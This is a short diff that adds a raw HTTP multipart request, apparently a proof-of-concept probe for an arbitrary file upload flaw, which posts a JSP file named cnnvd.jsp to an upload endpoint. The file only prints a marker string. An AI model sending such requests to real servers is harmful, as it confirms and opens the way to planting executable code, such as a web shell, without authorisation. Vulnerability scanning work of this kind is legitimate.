@@ -1,0 +1,11 @@
+POST /dm/dispatch/user/upload HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=7f337fc0-fee0-4449-bbec-b8d835043812
+
+--7f337fc0-fee0-4449-bbec-b8d835043812
+Content-Disposition: form-data; name="file"; filename="cnnvd.jsp"
+Content-Type: application/octet-stream;charset=utf-8
+Content-Length: 34
+
+<% out.print("cnnvd123456789"); %>
+--7f337fc0-fee0-4449-bbec-b8d835043812--
